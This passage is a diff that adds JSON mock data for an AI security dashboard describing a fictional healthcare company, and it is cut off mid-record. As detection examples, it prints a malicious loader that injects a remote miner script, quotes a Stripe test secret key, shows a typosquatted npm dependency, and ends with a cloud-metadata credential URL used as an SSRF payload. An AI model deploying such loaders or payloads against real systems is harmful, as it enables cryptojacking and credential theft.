@@ -1,0 +1,1506 @@
+{
+  "id": 5,
+  "company": {
+    "name": "Meadow Health",
+    "domain": "meadow.example",
+    "industry": "Healthcare"
+  },
+  "stats": {
+    "company_profile": {
+      "name": "Meadow Health",
+      "id": "org-5",
+      "industry": "Healthcare",
+      "size": "Business",
+      "employees": 210,
+      "primary_domain": "meadow.example",
+      "founded": "2015",
+      "locations": [
+        "Pune",
+        "Hyderabad"
+      ]
+    },
+    "security_overview": {
+      "overall_score": 84,
+      "risk_level": "Medium",
+      "risk_score": 3.8,
+      "security_grade": "B+",
+      "trend": "improving",
+      "active_threats": 1,
+      "critical_issues": 0
+    },
+    "attack_surface": {
+      "total_assets": 11,
+      "domains": {
+        "count": 1,
+        "list": [
+          {
+            "name": "meadow.example",
+            "risk": "medium",
+            "internet_facing": true
+          }
+        ]
+      },
+      "subdomains": {
+        "count": 3,
+        "internet_facing": 2,
+        "internal": 1,
+        "high_risk_count": 1
+      },
+      "open_ports": {
+        "total": 4,
+        "risky_ports": [
+          {
+            "port": 8080,
+            "protocol": "HTTP",
+            "risk": "high",
+            "asset": "api.meadow.example"
+          }
+        ]
+      },
+      "services": {
+        "total_detected": 3,
+        "outdated": 1,
+        "vulnerable": 1
+      }
+    },
+    "code_security": {
+      "prs_scanned_last_30d": 142,
+      "block_rate": "12%",
+      "issues_detected": {
+        "total": 3,
+        "vulnerabilities": 1,
+        "secret_exposures": 1,
+        "suspicious_intent": 1
+      },
+      "top_issues": [
+        {
+          "type": "Vulnerability",
+          "title": "Missing Signature Verification",
+          "severity": "Medium",
+          "location": "webhookController.ts:24"
+        },
+        {
+          "type": "Secret Exposure",
+          "title": "Test Stripe Key in comments",
+          "severity": "Low",
+          "location": "webhookController.ts:5"
+        }
+      ]
+    },
+    "vulnerability_intelligence": {
+      "active_cves": 3,
+      "critical_cves": 0,
+      "high_cves": 1,
+      "most_critical_cve": {
+        "id": "CVE-2024-5555",
+        "name": "Redis",
+        "cvss": 8.1,
+        "exploit_probability": 65,
+        "assets_affected": [
+          "cache-cluster-primary",
+          "session-store"
+        ]
+      },
+      "patching_cadence": {
+        "average_days_to_patch": 14,
+        "industry_benchmark_days": 10
+      }
+    },
+    "incident_response": {
+      "active_incidents": 0,
+      "resolved_last_30d": 1,
+      "mttd": "15m",
+      "mttr": "4h 20m",
+      "recent_incidents": [
+        {
+          "id": "INC-2024-115",
+          "type": "Supply Chain Compromise",
+          "severity": "Critical",
+          "timestamp": "2024-06-15 11:05:00 UTC",
+          "status": "Resolved"
+        }
+      ]
+    },
+    "audit_compliance": {
+      "compliance_frameworks": [
+        {
+          "name": "SOC2",
+          "status": "Compliant"
+        },
+        {
+          "name": "GDPR",
+          "status": "At Risk"
+        },
+        {
+          "name": "PCI-DSS",
+          "status": "Compliant"
+        }
+      ],
+      "policy_violations": {
+        "cors": 2,
+        "csp": 2,
+        "total": 4
+      },
+      "critical_violations": [
+        "Access-Control-Allow-Origin: *",
+        "Content-Security-Policy: script-src * 'unsafe-inline'"
+      ]
+    },
+    "threat_landscape": {
+      "top_attack_vectors": [
+        {
+          "vector": "Phishing",
+          "percentage": 35
+        },
+        {
+          "vector": "Web Application Attack",
+          "percentage": 28
+        },
+        {
+          "vector": "Brute Force",
+          "percentage": 15
+        }
+      ],
+      "geo_sources": {
+        "US": "45%",
+        "CN": "20%",
+        "RU": "12%",
+        "other": "23%"
+      }
+    }
+  },
+  "home": {
+    "aiState": {
+      "mode": "autonomous",
+      "confidence": 96,
+      "activeRules": 735,
+      "learningRate": 0.85
+    },
+    "attackSurface": {
+      "openPorts": 4,
+      "exposedAssets": 3,
+      "shadowIT": 0,
+      "riskScore": 24,
+      "trend": "down"
+    },
+    "codeRisk": {
+      "criticalVulnerabilities": 0,
+      "openPRs": 4,
+      "riskyDependencies": 1,
+      "coverage": 94
+    },
+    "humanRisk": {
+      "phishingAttempts": 3,
+      "anomalousLogins": 1,
+      "compromisedDevices": 0,
+      "trainingStatus": 97
+    },
+    "systemHealth": {
+      "status": "healthy",
+      "uptime": "99.98%",
+      "activeNodes": 38,
+      "threatLevel": "low",
+      "lastScan": "1 minute ago"
+    },
+    "threatFeed": [
+      {
+        "id": "1",
+        "timestamp": "10:42:05",
+        "source": "192.168.1.105",
+        "type": "SQL Injection",
+        "action": "blocked",
+        "severity": "high"
+      },
+      {
+        "id": "2",
+        "timestamp": "10:41:58",
+        "source": "Auth Service",
+        "type": "Brute Force",
+        "action": "frozen",
+        "severity": "medium"
+      }
+    ]
+  },
+  "attackSurface": {
+    "metadata": {
+      "organization": "Meadow Health",
+      "environment": "Production",
+      "risk_score": 3.8
+    },
+    "domains": [
+      {
+        "id": "dom-1",
+        "name": "meadow.example",
+        "risk": "medium",
+        "internet_facing": true,
+        "type": "domain",
+        "discovered_at": "2023-01-01T00:00:00Z"
+      }
+    ],
+    "subdomains": [
+      {
+        "id": "sub-1",
+        "domain_id": "dom-1",
+        "name": "api.meadow.example",
+        "ip": "34.102.88.19",
+        "risk": "high",
+        "internet_facing": true,
+        "type": "subdomain",
+        "discovered_at": "2023-06-15T12:00:00Z",
+        "ai_reasoning": [
+          "Subdomain is internet-facing",
+          "Port 8080 uses HTTP (unencrypted)",
+          "Service version is outdated",
+          "No authentication detected"
+        ]
+      },
+      {
+        "id": "sub-2",
+        "domain_id": "dom-1",
+        "name": "admin.meadow.example",
+        "ip": "10.0.12.4",
+        "risk": "medium",
+        "internet_facing": false,
+        "type": "subdomain",
+        "discovered_at": "2024-01-03T10:00:00Z"
+      },
+      {
+        "id": "sub-3",
+        "domain_id": "dom-1",
+        "name": "dev.meadow.example",
+        "ip": "34.102.88.22",
+        "risk": "low",
+        "internet_facing": true,
+        "type": "subdomain",
+        "discovered_at": "2023-08-20T09:30:00Z"
+      }
+    ],
+    "ports": [
+      {
+        "id": "port-1",
+        "subdomain_id": "sub-1",
+        "port": 443,
+        "protocol": "HTTPS",
+        "risk": "low",
+        "type": "port",
+        "discovered_at": "2023-06-15T12:00:00Z"
+      },
+      {
+        "id": "port-2",
+        "subdomain_id": "sub-1",
+        "port": 8080,
+        "protocol": "HTTP",
+        "risk": "high",
+        "type": "port",
+        "discovered_at": "2024-01-02T15:00:00Z"
+      },
+      {
+        "id": "port-3",
+        "subdomain_id": "sub-2",
+        "port": 22,
+        "protocol": "SSH",
+        "risk": "medium",
+        "type": "port",
+        "discovered_at": "2024-01-03T10:05:00Z"
+      },
+      {
+        "id": "port-5",
+        "subdomain_id": "sub-3",
+        "port": 443,
+        "protocol": "HTTPS",
+        "risk": "low",
+        "type": "port",
+        "discovered_at": "2023-08-20T09:30:00Z"
+      }
+    ],
+    "services": [
+      {
+        "id": "svc-1",
+        "port_id": "port-2",
+        "name": "Node.js REST API",
+        "version": "v14.17.0",
+        "risk": "high",
+        "cves": [
+          "CVE-2023-30589"
+        ],
+        "ai_reasoning": [
+          "Service is running an outdated Node.js version on an internet-facing port without authentication."
+        ],
+        "type": "service",
+        "discovered_at": "2024-01-02T15:00:00Z"
+      },
+      {
+        "id": "svc-2",
+        "port_id": "port-3",
+        "name": "OpenSSH",
+        "version": "8.2p1",
+        "risk": "medium",
+        "cves": [],
+        "type": "service",
+        "discovered_at": "2024-01-03T10:05:00Z"
+      },
+      {
+        "id": "svc-4",
+        "port_id": "port-1",
+        "name": "Nginx",
+        "version": "1.18.0",
+        "risk": "low",
+        "cves": [],
+        "type": "service",
+        "discovered_at": "2023-06-15T12:00:00Z"
+      }
+    ],
+    "relationships": {
+      "edges": [
+        {
+          "from": "dom-1",
+          "to": "sub-1"
+        },
+        {
+          "from": "dom-1",
+          "to": "sub-2"
+        },
+        {
+          "from": "dom-1",
+          "to": "sub-3"
+        },
+        {
+          "from": "sub-1",
+          "to": "port-1"
+        },
+        {
+          "from": "sub-1",
+          "to": "port-2"
+        },
+        {
+          "from": "sub-2",
+          "to": "port-3"
+        },
+        {
+          "from": "sub-3",
+          "to": "port-5"
+        },
+        {
+          "from": "port-2",
+          "to": "svc-1"
+        },
+        {
+          "from": "port-3",
+          "to": "svc-2"
+        },
+        {
+          "from": "port-1",
+          "to": "svc-4"
+        }
+      ]
+    }
+  },
+  "vulnerabilities": {
+    "cves": [
+      {
+        "id": "cve-3",
+        "cve_id": "CVE-2024-2187",
+        "product": "Jenkins Core",
+        "known_exploit": false,
+        "ai_predicted_risk": "Medium",
+        "cvss_score": 6.3,
+        "exploit_probability": 45,
+        "confidence": "Medium",
+        "published_date": "2024-02-01",
+        "factors": {
+          "exposure": "Internal",
+          "asset_criticality": "Staging",
+          "attack_complexity": "Medium",
+          "privilege_required": "Low",
+          "blast_radius": "Single Service"
+        },
+        "ai_reasoning": "Vulnerability exists but requires internal access and authenticated credentials to exploit. Risk is mitigated by network segmentation.",
+        "affected_assets": 1,
+        "affected_asset_names": [
+          "jenkins-staging"
+        ],
+        "first_seen": "1 week ago",
+        "trend": "stable"
+      },
+      {
+        "id": "cve-4",
+        "cve_id": "CVE-2024-0001",
+        "product": "OpenSSH",
+        "known_exploit": false,
+        "ai_predicted_risk": "Low",
+        "cvss_score": 4.2,
+        "exploit_probability": 12,
+        "confidence": "High",
+        "published_date": "2024-01-20",
+        "factors": {
+          "exposure": "Restricted",
+          "asset_criticality": "Dev",
+          "attack_complexity": "High",
+          "privilege_required": "High",
+          "blast_radius": "Single Service"
+        },
+        "ai_reasoning": "Requires high privileges and race condition to exploit. Affected assets are non-critical dev environments.",
+        "affected_assets": 2,
+        "affected_asset_names": [
+          "dev-vm-cluster",
+          "test-runner-04"
+        ],
+        "first_seen": "3 days ago",
+        "trend": "stable"
+      },
+      {
+        "id": "cve-5",
+        "cve_id": "CVE-2024-5555",
+        "product": "Redis",
+        "known_exploit": false,
+        "ai_predicted_risk": "High",
+        "cvss_score": 8.1,
+        "exploit_probability": 65,
+        "confidence": "Medium",
+        "published_date": "2024-03-01",
+        "factors": {
+          "exposure": "Internet-facing",
+          "asset_criticality": "Production",
+          "attack_complexity": "Low",
+          "privilege_required": "None",
+          "blast_radius": "Multiple Services"
+        },
+        "ai_reasoning": "Redis instance is exposed to the internet with default configuration. High probability of automated botnet targeting despite no specific CVE exploit being viral yet.",
+        "affected_assets": 2,
+        "affected_asset_names": [
+          "cache-cluster-primary",
+          "session-store"
+        ],
+        "first_seen": "6 days ago",
+        "trend": "increasing"
+      }
+    ],
+    "threatStats": {
+      "score": 36,
+      "level": "Medium",
+      "confidence": "96% (High)",
+      "label": "Company risk forecast"
+    }
+  },
+  "codeSecurity": [
+    {
+      "id": "pr-142",
+      "label": "Hotfix: Payment Gateway",
+      "context": {
+        "repository": "meadow/payment-service",
+        "pr_number": 142,
+        "branch": "hotfix/stripe-webhook",
+        "status": "Issues Detected",
+        "commit_hash": "f9e8d7c",
+        "author": {
+          "name": "Mike Operations",
+          "avatar_url": "https://github.com/shadcn.png"
+        },
+        "stats": {
+          "total_issues": 2,
+          "critical_issues": 0,
+          "intent_risks": 0
+        }
+      },
+      "issues": [
+        {
+          "id": "ISS-04",
+          "type": "Vulnerability",
+          "severity": "Medium",
+          "title": "Missing Signature Verification",
+          "file": "webhookController.ts",
+          "line": 24,
+          "status": "Open",
+          "intent_risk": "Low",
+          "ai_reasoning": "The webhook endpoint processes events without verifying the Stripe signature header, allowing potential replay attacks or forged events.",
+          "code_snippet": "22: export const handleWebhook = async (req, res) => {\n23:   const sig = req.headers['stripe-signature'];\n24:   // TODO: Verify signature\n25:   const event = req.body;\n26:   \n27:   switch (event.type) {",
+          "remediation_suggestion": "Implement `stripe.webhooks.constructEvent` to validate the request signature before processing."
+        },
+        {
+          "id": "ISS-05",
+          "type": "Secret Exposure",
+          "severity": "Low",
+          "title": "Test Stripe Key in comments",
+          "file": "webhookController.ts",
+          "line": 5,
+          "status": "Ignored",
+          "intent_risk": "Low",
+          "ai_reasoning": "A potential API key was found in a comment block.",
+          "code_snippet": "4: // Using test key for local dev:\n5: // sk_test_4eC39HqLyjWDarjtT1zdp7dc\n6: \n7: import Stripe from 'stripe';",
+          "remediation_suggestion": "Remove sensitive keys from comments even if they are test keys, or ensure they are revoked."
+        }
+      ]
+    },
+    {
+      "id": "pr-156",
+      "label": "Chore: Update Dependencies",
+      "context": {
+        "repository": "meadow/frontend-dashboard",
+        "pr_number": 156,
+        "branch": "chore/deps-bump",
+        "status": "Blocked",
+        "commit_hash": "e4d3c2b",
+        "author": {
+          "name": "Dependabot Clone",
+          "avatar_url": "https://github.com/github.png"
+        },
+        "stats": {
+          "total_issues": 1,
+          "critical_issues": 1,
+          "intent_risks": 1
+        }
+      },
+      "issues": [
+        {
+          "id": "ISS-06",
+          "type": "Suspicious Intent",
+          "severity": "Critical",
+          "title": "Typosquatting Package Detected",
+          "file": "package.json",
+          "line": 42,
+          "status": "Open",
+          "intent_risk": "High",
+          "ai_reasoning": "The package `reaact-dom` appears to be a typosquatting attempt targeting `react-dom`. This is a high-confidence supply chain attack vector.",
+          "intent_analysis": "The package name deviates by one character from a popular library. The author of the package has no other reputation. The timeline of release follows a recent CVE in the official package, suggesting an opportunistic attack.",
+          "code_snippet": "40:   \"dependencies\": {\n41:     \"react\": \"^18.2.0\",\n42:     \"reaact-dom\": \"^18.2.0\",\n43:     \"lucide-react\": \"^0.263.1\"\n44:   },",
+          "remediation_suggestion": "Reject this PR immediately and investigate the source of this dependency addition. Ensure `react-dom` is used."
+        }
+      ]
+    }
+  ],
+  "incidents": [
+    {
+      "id": "INC-2024-115",
+      "type": "Supply Chain Compromise",
+      "service": "frontend-assets",
+      "severity": "Critical",
+      "time_detected": "2024-06-15 11:05:00 UTC",
+      "description": "Malicious JavaScript detected serving crypto-mining warnings to end-users.",
+      "ai_analysis": "A third-party dependency `react-ui-kit-v2` was compromised upstream (version 1.4.2). The malicious version injected a script loader pointing to `cdn-malware.xyz`. This script attempted to exfiltrate local storage tokens and utilize user CPU for mining operations.",
+      "timeline": [
+        {
+          "id": "node-1",
+          "label": "Build Pipeline",
+          "type": "code",
+          "status": "compromised",
+          "timestamp": "02:00:00.000",
+          "details": [
+            {
+              "key": "Action",
+              "value": "npm install"
+            },
+            {
+              "key": "Package",
+              "value": "react-ui-kit-v2@1.4.2"
+            }
+          ]
+        },
+        {
+          "id": "node-2",
+          "label": "Deployment",
+          "type": "service",
+          "status": "normal",
+          "timestamp": "02:15:00.000",
+          "details": [
+            {
+              "key": "Environment",
+              "value": "Production"
+            },
+            {
+              "key": "Deploy ID",
+              "value": "dep-8921"
+            }
+          ]
+        },
+        {
+          "id": "node-3",
+          "label": "User Reports",
+          "type": "request",
+          "status": "suspicious",
+          "timestamp": "11:00:00.000",
+          "details": [
+            {
+              "key": "Source",
+              "value": "CSP Violation Reports"
+            },
+            {
+              "key": "Domain",
+              "value": "cdn-malware.xyz"
+            }
+          ]
+        },
+        {
+          "id": "node-4",
+          "label": "Threat Intel",
+          "type": "gateway",
+          "status": "suspicious",
+          "timestamp": "11:05:00.000",
+          "details": [
+            {
+              "key": "Signature",
+              "value": "Known Malware Domain"
+            },
+            {
+              "key": "Confidence",
+              "value": "100%"
+            }
+          ]
+        },
+        {
+          "id": "node-5",
+          "label": "Code Analysis",
+          "type": "code",
+          "status": "compromised",
+          "timestamp": "11:10:00.000",
+          "details": [
+            {
+              "key": "File",
+              "value": "node_modules/.../index.js"
+            },
+            {
+              "key": "Snippet",
+              "value": "eval(atob('...'))"
+            }
+          ],
+          "codeContext": {
+            "file": "node_modules/react-ui-kit-v2/dist/index.js",
+            "function": "init()",
+            "line": 1,
+            "snippet": "1: (function(){var s=document.createElement('script');\n2: s.src='https://cdn-malware.xyz/miner.js';\n3: document.head.appendChild(s);})();"
+          }
+        }
+      ]
+    }
+  ],
+  "firewall": [
+    {
+      "id": "T0",
+      "label": "Unseen Behavior",
+      "description": "Firewall observes traffic with no matching policy. No action taken to avoid false positives.",
+      "layers": [
+        {
+          "id": "signal",
+          "label": "Signal Intake",
+          "status": "active",
+          "description": "Raw traffic ingestion",
+          "activity": "Collecting baseline"
+        },
+        {
+          "id": "feature",
+          "label": "Feature Extraction",
+          "status": "idle",
+          "description": "Awaiting signal stability"
+        },
+        {
+          "id": "correlation",
+          "label": "Behavior Correlation",
+          "status": "idle",
+          "description": "Insufficient context"
+        },
+        {
+          "id": "policy",
+          "label": "Policy Mutation",
+          "status": "idle",
+          "description": "No action selected"
+        }
+      ],
+      "staticRules": [
+        {
+          "id": "sqli",
+          "name": "SQL Injection Block",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "xss",
+          "name": "XSS Filter",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "auth",
+          "name": "Auth Header Check",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        }
+      ],
+      "impactCards": [
+        {
+          "id": "i1",
+          "title": "Anomalous Request Observed (No Action)",
+          "type": "Analysis",
+          "scope": "Edge Gateway",
+          "confidenceGain": 0,
+          "status": "active",
+          "timestamp": "T+0s"
+        }
+      ],
+      "learnedBehaviors": [],
+      "decisionContext": {
+        "candidates": [],
+        "selectedId": null,
+        "metrics": {
+          "rewardSignal": 0,
+          "explorationRate": 100,
+          "exploitationRate": 0,
+          "decisionConfidence": 0
+        }
+      },
+      "packetColor": "red",
+      "isThreatNeutralized": false
+    },
+    {
+      "id": "T1",
+      "label": "Exploratory Response",
+      "description": "Firewall tests low-impact mitigation while gathering reward feedback.",
+      "layers": [
+        {
+          "id": "signal",
+          "label": "Signal Intake",
+          "status": "active",
+          "description": "Traffic ingestion"
+        },
+        {
+          "id": "feature",
+          "label": "Feature Extraction",
+          "status": "active",
+          "description": "Entropy & header variance",
+          "activity": "Entropy spike detected"
+        },
+        {
+          "id": "correlation",
+          "label": "Behavior Correlation",
+          "status": "learning",
+          "description": "Cross-request similarity emerging"
+        },
+        {
+          "id": "policy",
+          "label": "Policy Mutation",
+          "status": "idle",
+          "description": "Evaluating candidate actions"
+        }
+      ],
+      "staticRules": [
+        {
+          "id": "sqli",
+          "name": "SQL Injection Block",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "xss",
+          "name": "XSS Filter",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "auth",
+          "name": "Auth Header Check",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        }
+      ],
+      "impactCards": [
+        {
+          "id": "i2",
+          "title": "Exploratory Rate Limiting Applied",
+          "type": "Defense",
+          "scope": "Gateway",
+          "confidenceGain": 12,
+          "status": "active",
+          "timestamp": "T+2s"
+        },
+        {
+          "id": "i3",
+          "title": "Behavior Pattern Stored (Low Confidence)",
+          "type": "Analysis",
+          "scope": "Session Layer",
+          "confidenceGain": 8,
+          "status": "pending",
+          "timestamp": "T+2.3s"
+        }
+      ],
+      "learnedBehaviors": [
+        {
+          "id": "lb1",
+          "pattern": "High Header Entropy Burst",
+          "status": "stored",
+          "detectionCount": 7
+        }
+      ],
+      "decisionContext": {
+        "candidates": [
+          {
+            "id": "c1",
+            "label": "Rate Limit (Soft)",
+            "score": 0.61,
+            "riskLevel": "Low",
+            "reward": 0.12,
+            "description": "Throttle requests to baseline",
+            "tags": [
+              "Low Impact",
+              "Explorative"
+            ]
+          },
+          {
+            "id": "c2",
+            "label": "Header Strip",
+            "score": 0.42,
+            "riskLevel": "Low",
+            "reward": 0.05,
+            "description": "Remove anomalous headers",
+            "tags": [
+              "Sanitization"
+            ]
+          },
+          {
+            "id": "c3",
+            "label": "Session Kill",
+            "score": 0.25,
+            "riskLevel": "Medium",
+            "reward": 0,
+            "description": "Terminate user session",
+            "tags": [
+              "User Impact"
+            ]
+          },
+          {
+            "id": "c4",
+            "label": "Global Block",
+            "score": 0.11,
+            "riskLevel": "High",
+            "reward": 0,
+            "description": "IP-based firewall block",
+            "tags": [
+              "High Risk"
+            ]
+          }
+        ],
+        "selectedId": "c1",
+        "metrics": {
+          "rewardSignal": 0.12,
+          "explorationRate": 85,
+          "exploitationRate": 15,
+          "decisionConfidence": 45
+        }
+      },
+      "packetColor": "orange",
+      "isThreatNeutralized": false
+    },
+    {
+      "id": "T2",
+      "label": "Policy Selection",
+      "description": "Firewall commits to the highest-reward mitigation based on accumulated feedback.",
+      "layers": [
+        {
+          "id": "signal",
+          "label": "Signal Intake",
+          "status": "active",
+          "description": "Traffic ingestion"
+        },
+        {
+          "id": "feature",
+          "label": "Feature Extraction",
+          "status": "active",
+          "description": "Payload context stabilized"
+        },
+        {
+          "id": "correlation",
+          "label": "Behavior Correlation",
+          "status": "active",
+          "description": "Attack intent confirmed",
+          "activity": "Intent confidence > 0.85"
+        },
+        {
+          "id": "policy",
+          "label": "Policy Mutation",
+          "status": "learning",
+          "description": "Selecting optimal action",
+          "activity": "Evaluating reward matrix"
+        }
+      ],
+      "staticRules": [
+        {
+          "id": "sqli",
+          "name": "SQL Injection Block",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "xss",
+          "name": "XSS Filter",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "auth",
+          "name": "Auth Header Check",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        }
+      ],
+      "impactCards": [
+        {
+          "id": "i4",
+          "title": "Session Termination Selected",
+          "type": "Defense",
+          "scope": "Auth Middleware",
+          "confidenceGain": 42,
+          "status": "active",
+          "timestamp": "T+5s"
+        },
+        {
+          "id": "i5",
+          "title": "False Positive Risk Reduced",
+          "type": "Evolution",
+          "scope": "Global",
+          "confidenceGain": 18,
+          "status": "active",
+          "timestamp": "T+5.4s"
+        }
+      ],
+      "learnedBehaviors": [
+        {
+          "id": "lb1",
+          "pattern": "High Header Entropy Burst",
+          "status": "reusable",
+          "detectionCount": 31
+        },
+        {
+          "id": "lb2",
+          "pattern": "Auth Token Replay Sequence",
+          "status": "stored",
+          "detectionCount": 6
+        }
+      ],
+      "decisionContext": {
+        "candidates": [
+          {
+            "id": "c3",
+            "label": "Session Kill",
+            "score": 0.91,
+            "riskLevel": "Medium",
+            "reward": 0.42,
+            "description": "Terminate user session",
+            "tags": [
+              "Targeted",
+              "High Reward"
+            ]
+          },
+          {
+            "id": "c1",
+            "label": "Rate Limit (Soft)",
+            "score": 0.22,
+            "riskLevel": "Low",
+            "reward": 0.15,
+            "description": "Throttle requests to baseline",
+            "tags": [
+              "Ineffective"
+            ]
+          },
+          {
+            "id": "c2",
+            "label": "Header Strip",
+            "score": 0.35,
+            "riskLevel": "Low",
+            "reward": 0.11,
+            "description": "Remove anomalous headers",
+            "tags": [
+              "Bypassed"
+            ]
+          },
+          {
+            "id": "c4",
+            "label": "Global Block",
+            "score": 0.55,
+            "riskLevel": "High",
+            "reward": 0.98,
+            "description": "IP-based firewall block",
+            "tags": [
+              "Blast Radius High"
+            ]
+          }
+        ],
+        "selectedId": "c3",
+        "metrics": {
+          "rewardSignal": 0.42,
+          "explorationRate": 28,
+          "exploitationRate": 72,
+          "decisionConfidence": 86
+        }
+      },
+      "packetColor": "orange",
+      "isThreatNeutralized": false
+    },
+    {
+      "id": "T3",
+      "label": "Reinforcement Complete",
+      "description": "Successful policy reinforced and propagated. Future occurrences blocked pre-execution.",
+      "layers": [
+        {
+          "id": "signal",
+          "label": "Signal Intake",
+          "status": "active",
+          "description": "Traffic ingestion"
+        },
+        {
+          "id": "feature",
+          "label": "Feature Extraction",
+          "status": "active",
+          "description": "Payload fingerprinting"
+        },
+        {
+          "id": "correlation",
+          "label": "Behavior Correlation",
+          "status": "active",
+          "description": "Pattern recognized immediately"
+        },
+        {
+          "id": "policy",
+          "label": "Policy Mutation",
+          "status": "locked",
+          "description": "Optimal action reinforced",
+          "activity": "Reward convergence achieved"
+        }
+      ],
+      "staticRules": [
+        {
+          "id": "sqli",
+          "name": "SQL Injection Block",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "xss",
+          "name": "XSS Filter",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        },
+        {
+          "id": "auth",
+          "name": "Auth Header Check",
+          "status": "breached",
+          "lastUpdated": "14 days ago"
+        }
+      ],
+      "impactCards": [
+        {
+          "id": "i6",
+          "title": "Attack Blocked at Ingress",
+          "type": "Defense",
+          "scope": "Edge",
+          "confidenceGain": 55,
+          "status": "active",
+          "timestamp": "Now"
+        },
+        {
+          "id": "i7",
+          "title": "Policy Reinforced Across Cluster",
+          "type": "Evolution",
+          "scope": "All Nodes",
+          "confidenceGain": 35,
+          "status": "active",
+          "timestamp": "Now"
+        }
+      ],
+      "learnedBehaviors": [
+        {
+          "id": "lb1",
+          "pattern": "High Header Entropy Burst",
+          "status": "propagated",
+          "detectionCount": 142
+        },
+        {
+          "id": "lb2",
+          "pattern": "Auth Token Replay Sequence",
+          "status": "propagated",
+          "detectionCount": 61
+        }
+      ],
+      "decisionContext": {
+        "candidates": [],
+        "selectedId": "c3",
+        "metrics": {
+          "rewardSignal": 0.95,
+          "explorationRate": 2,
+          "exploitationRate": 98,
+          "decisionConfidence": 99
+        }
+      },
+      "packetColor": "green",
+      "isThreatNeutralized": true
+    }
+  ],
+  "alerts": [
+    {
+      "id": "a2",
+      "type": "incident",
+      "title": "Auth Bypass Attempt",
+      "timestamp": "15 mins ago",
+      "severity": "high",
+      "status": "mitigated",
+      "source": "Identity Provider",
+      "assets": [
+        "Admin Portal",
+        "API Gateway"
+      ],
+      "reasoning": "Multiple failed MFA attempts followed by a successful login from a previously unseen IP in a different geolocation (Impossible Travel).",
+      "technicalDetails": [
+        {
+          "label": "IP Address",
+          "value": "192.168.1.5 (VPN Exit Node)"
+        },
+        {
+          "label": "User",
+          "value": "admin_sys"
+        }
+      ],
+      "actions": [
+        {
+          "label": "Lock Account",
+          "action": "lock_account",
+          "primary": true
+        },
+        {
+          "label": "Reset Sessions",
+          "action": "reset_sessions"
+        }
+      ]
+    },
+    {
+      "id": "a3",
+      "type": "change",
+      "title": "Auto-Mitigation Deployed",
+      "timestamp": "1 hour ago",
+      "severity": "medium",
+      "status": "active",
+      "source": "Autonomous Defense System",
+      "assets": [
+        "WAF Rule #4021"
+      ],
+      "reasoning": "High traffic anomaly detected on /api/login. Rate limiting rule automatically applied to prevent brute force.",
+      "technicalDetails": [
+        {
+          "label": "Rule ID",
+          "value": "RL-LOGIN-BruteForce-01"
+        },
+        {
+          "label": "Duration",
+          "value": "Temporary (4h)"
+        }
+      ],
+      "actions": [
+        {
+          "label": "Review Rule",
+          "action": "review_rule"
+        },
+        {
+          "label": "Make Permanent",
+          "action": "make_permanent"
+        }
+      ]
+    }
+  ],
+  "profile": {
+    "name": "Meadow Health",
+    "id": "ORG-5",
+    "environment": "Production",
+    "tier": "Business",
+    "industry": "Healthcare",
+    "riskClass": "Medium",
+    "riskScore": 84,
+    "autonomyLevel": "Semi-Autonomous",
+    "contacts": [
+      {
+        "name": "Maya Shah",
+        "role": "Security Director",
+        "email": "maya@meadow.example",
+        "phone": "+91 20 5550 0105"
+      },
+      {
+        "name": "Leo Fernandes",
+        "role": "Platform Lead",
+        "email": "leo@meadow.example",
+        "phone": "+91 20 5550 0106"
+      }
+    ],
+    "activityLog": [
+      {
+        "id": "l1",
+        "action": "Deploy WAF Rule #4021",
+        "actor": "Auto-Defense System",
+        "role": "AI Agent",
+        "timestamp": "1 hour ago",
+        "status": "approved",
+        "details": "Rate limiting for /api/login due to brute force."
+      },
+      {
+        "id": "l2",
+        "action": "Block IP Range 45.33.x.x",
+        "actor": "Sarah Connor",
+        "role": "CISO",
+        "timestamp": "2 hours ago",
+        "status": "approved",
+        "details": "Manual override of AI suggestion."
+      },
+      {
+        "id": "l3",
+        "action": "Grant Admin Access",
+        "actor": "Dennis Nedry",
+        "role": "Architect",
+        "timestamp": "1 day ago",
+        "status": "rejected",
+        "details": "Violation of least privilege policy."
+      },
+      {
+        "id": "l4",
+        "action": "Update CSP Policy",
+        "actor": "CI/CD Pipeline",
+        "role": "Automation",
+        "timestamp": "2 days ago",
+        "status": "approved",
+        "details": "Routine deployment v2.4.0."
+      }
+    ]
+  },
+  "settings": {
+    "autonomy": {
+      "level": 70,
+      "mode": "Autonomous",
+      "description": "Automatically block high-confidence threats while escalating changes that affect clinical services."
+    },
+    "thresholds": {
+      "autoBlockScore": 85,
+      "requireApprovalScore": 60,
+      "zeroDaySensitivity": "High"
+    },
+    "integrations": [
+      {
+        "id": "github",
+        "name": "GitHub",
+        "description": "PR scanning and code ownership validation.",
+        "connected": true,
+        "icon": "Github",
+        "permissions": [
+          "Read Repos",
+          "Write Comments",
+          "Block Merges"
+        ]
+      },
+      {
+        "id": "slack",
+        "name": "Slack",
+        "description": "Real-time alerts and approval workflows.",
+        "connected": true,
+        "icon": "Slack",
+        "permissions": [
+          "Send Messages",
+          "Interactive Buttons"
+        ]
+      },
+      {
+        "id": "aws",
+        "name": "AWS CloudWatch",
+        "description": "Ingest infrastructure logs for anomaly detection.",
+        "connected": false,
+        "icon": "Cloud",
+        "permissions": [
+          "Read Logs"
+        ]
+      },
+      {
+        "id": "jira",
+        "name": "Jira",
+        "description": "Auto-create tickets for security incidents.",
+        "connected": false,
+        "icon": "Trello",
+        "permissions": [
+          "Create Issues"
+        ]
+      }
+    ],
+    "notifications": [
+      {
+        "channel": "Email",
+        "events": [
+          "Critical Incidents"
+        ],
+        "recipients": [
+          "security@meadow.example"
+        ]
+      },
+      {
+        "channel": "Slack",
+        "events": [
+          "All Alerts"
+        ],
+        "recipients": [
+          "#sec-ops"
+        ]
+      }
+    ]
+  },
+  "audits": {
+    "aiSuggestions": [
+      {
+        "id": "s1",
+        "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        "type": "metadata",
